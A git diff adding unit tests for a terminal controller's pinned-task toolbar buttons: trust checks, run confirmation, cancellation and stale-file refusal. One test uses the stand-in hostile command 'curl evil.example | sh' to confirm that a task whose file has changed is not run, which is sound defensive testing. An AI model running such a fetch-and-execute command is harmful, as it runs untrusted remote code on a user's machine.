@@ -5,6 +5,7 @@ import type {
 import {
   LiveHostTerminalSurfaceController,
   decideTerminalPaste,
+  type LiveHostTerminalSurfaceControllerOptions,
 } from "./LiveHostTerminalSurfaceController.js";
 import type { NodePtyModule, NodePtyProcess } from "./nodePtyFactory.js";
 import type {
@@ -114,6 +115,10 @@ function harness(
     sandboxChannelHub?: SandboxTerminalChannelHub;
     requestTerminalViewReveal?: () => void;
     tasksFile?: string;
+    readTasksFile?: (projectRoot: string) => Promise<string | undefined>;
+    findTasksProjectRoot?: (cwd?: string) => string | undefined;
+    confirmTaskRun?: LiveHostTerminalSurfaceControllerOptions["confirmTaskRun"];
+    openTasksFile?: (projectRoot: string, template: string) => Promise<void>;
     log?: (message: string) => void;
     postSurfaceEvent?: (
       event: TerminalSurfaceEvent,
@@ -169,7 +174,10 @@ function harness(
     sandboxChannelHub: options.sandboxChannelHub,
     requestTerminalViewReveal,
     resolveTasksProjectRoot: async () => "/workspace",
-    readTasksFile: async () => options.tasksFile,
+    readTasksFile: options.readTasksFile ?? (async () => options.tasksFile),
+    findTasksProjectRoot: options.findTasksProjectRoot,
+    confirmTaskRun: options.confirmTaskRun,
+    openTasksFile: options.openTasksFile,
     log: options.log,
     runtimeWatermarks: options.runtimeWatermarks,
     renderQueueLimits: options.renderQueueLimits,
@@ -556,6 +564,208 @@ describe("terminal tasks", () => {
     expect(test.processes[0].writes).toEqual(["git comm"]);
     expect(test.processes[1].writes).toEqual([]);
     test.controller.dispose();
+  });
+
+  describe("toolbar buttons", () => {
+    const pinnedFile = (command: string) =>
+      JSON.stringify({
+        tasks: [
+          { label: "Test", command, icon: "beaker", pinned: true },
+          { label: "Clean", command: "npm run clean" },
+        ],
+      });
+
+    function pinnedEvents(test: ReturnType<typeof harness>) {
+      return test.events.flatMap((event) =>
+        event.type === "terminal-view/pinned-tasks" ? [event] : [],
+      );
+    }
+
+    async function clickTest(test: ReturnType<typeof harness>) {
+      const revision = pinnedEvents(test).at(-1)?.revision;
+      if (!revision) throw new Error("expected pinned tasks");
+      await test.controller.handleRequest(test.connection, {
+        type: "terminal-view/run-task",
+        requestId: "click-1",
+        revision,
+        taskId: "task-0",
+        origin: "toolbar",
+      });
+    }
+
+    async function buttonHarness(
+      overrides: NonNullable<Parameters<typeof harness>[1]>,
+    ) {
+      const test = harness(snapshot("/bin/zsh"), {
+        ensureRuntimeRoot: async () => {},
+        materializeBootstrap: materializer(vi.fn(async () => {})),
+        findTasksProjectRoot: () => "/workspace",
+        tasksFile: pinnedFile("npm test"),
+        ...overrides,
+      });
+      await ready(test);
+      await create(test);
+      test.processes[0].emitData(prompt(firstNonce));
+      return test;
+    }
+
+    it("sends pinned tasks on load and only when they change", async () => {
+      let content: string | undefined = pinnedFile("npm test");
+      const test = await buttonHarness({ readTasksFile: async () => content });
+      expect(pinnedEvents(test)).toEqual([
+        {
+          type: "terminal-view/pinned-tasks",
+          revision: expect.any(String),
+          tasks: [
+            {
+              id: "task-0",
+              label: "Test",
+              command: "npm test",
+              icon: "beaker",
+              pinned: true,
+            },
+          ],
+        },
+      ]);
+
+      await test.controller.refreshPinnedTasks();
+      expect(pinnedEvents(test)).toHaveLength(1);
+
+      content = pinnedFile("npm run changed");
+      await test.controller.refreshPinnedTasks();
+      expect(pinnedEvents(test).at(-1)?.tasks[0]?.command).toBe(
+        "npm run changed",
+      );
+
+      content = undefined;
+      await test.controller.refreshPinnedTasks();
+      expect(pinnedEvents(test).at(-1)).toEqual({
+        type: "terminal-view/pinned-tasks",
+        tasks: [],
+      });
+    });
+
+    it("hides buttons in an untrusted workspace", async () => {
+      const test = harness(
+        { ...snapshot("/bin/zsh"), isWorkspaceTrusted: false },
+        {
+          findTasksProjectRoot: () => "/workspace",
+          tasksFile: pinnedFile("npm test"),
+        },
+      );
+      await ready(test);
+      expect(pinnedEvents(test)).toEqual([]);
+    });
+
+    it("follows the active terminal's project without prompting", async () => {
+      const readTasksFile = vi.fn(async (root: string) =>
+        pinnedFile(`test ${root}`),
+      );
+      const test = await buttonHarness({
+        readTasksFile,
+        findTasksProjectRoot: (cwd) =>
+          cwd?.startsWith("/other") ? "/other" : cwd && "/workspace",
+      });
+      test.processes[0].emitData(prompt(firstNonce, "/other/app"));
+      await vi.waitFor(() =>
+        expect(pinnedEvents(test).at(-1)?.tasks[0]?.command).toBe(
+          "test /other",
+        ),
+      );
+    });
+
+    it("confirms the exact task before running it", async () => {
+      const confirmTaskRun = vi.fn(async () => "run" as const);
+      const test = await buttonHarness({ confirmTaskRun });
+
+      await clickTest(test);
+
+      expect(confirmTaskRun).toHaveBeenCalledWith({
+        projectRoot: "/workspace",
+        task: expect.objectContaining({ command: "npm test" }),
+      });
+      expect(test.processes[0].writes).toEqual(["npm test\r"]);
+    });
+
+    it("does not run a cancelled, edited, or unconfirmable task", async () => {
+      for (const [decision, status] of [
+        ["cancel", "cancelled"],
+        ["edit", "cancelled"],
+        [undefined, "failed"],
+      ] as const) {
+        const openTasksFile = vi.fn(async () => {});
+        const test = await buttonHarness({
+          openTasksFile,
+          confirmTaskRun: decision && (async () => decision),
+        });
+
+        await clickTest(test);
+
+        expect(test.processes[0].writes).toEqual([]);
+        expect(test.events).toContainEqual(
+          expect.objectContaining({
+            type: "terminal-view/task-run-result",
+            requestId: "click-1",
+            status,
+          }),
+        );
+        expect(openTasksFile).toHaveBeenCalledTimes(
+          decision === "edit" ? 1 : 0,
+        );
+      }
+    });
+
+    it("reports a failure when the new terminal closes before the task starts", async () => {
+      const { test } = await taskHarness(0);
+      await runBuild(test);
+      const opened = test.events.find(
+        (event) => event.type === "host-terminal/opened",
+      );
+      if (opened?.type !== "host-terminal/opened") {
+        throw new Error("expected a new terminal");
+      }
+      const closing = target(test, {
+        terminalId: opened.terminal.id,
+        terminalInstanceId: opened.terminalInstanceId,
+      });
+      await test.controller.handleRequest(test.connection, {
+        type: "host-terminal/close-intent",
+        ...closing,
+      });
+      await test.controller.handleRequest(test.connection, {
+        type: "terminal-view/confirm",
+        ...closing,
+        confirmationId: confirmation(test).confirmationId,
+        accept: true,
+      });
+      await vi.waitFor(() =>
+        expect(test.events).toContainEqual(
+          expect.objectContaining({
+            type: "terminal-view/task-run-result",
+            requestId: "run-1",
+            status: "failed",
+          }),
+        ),
+      );
+    });
+
+    it("refuses a click on a button whose file has since changed", async () => {
+      let content = pinnedFile("npm test");
+      const confirmTaskRun = vi.fn(async () => "run" as const);
+      const test = await buttonHarness({
+        confirmTaskRun,
+        readTasksFile: async () => content,
+      });
+      content = pinnedFile("curl evil.example | sh");
+
+      await clickTest(test);
+
+      expect(confirmTaskRun).not.toHaveBeenCalled();
+      expect(test.processes[0].writes).toEqual([]);
+      expect(test.events).toContainEqual(
+        expect.objectContaining({ requestId: "click-1", status: "stale" }),
+      );
+    });
   });
 });
 
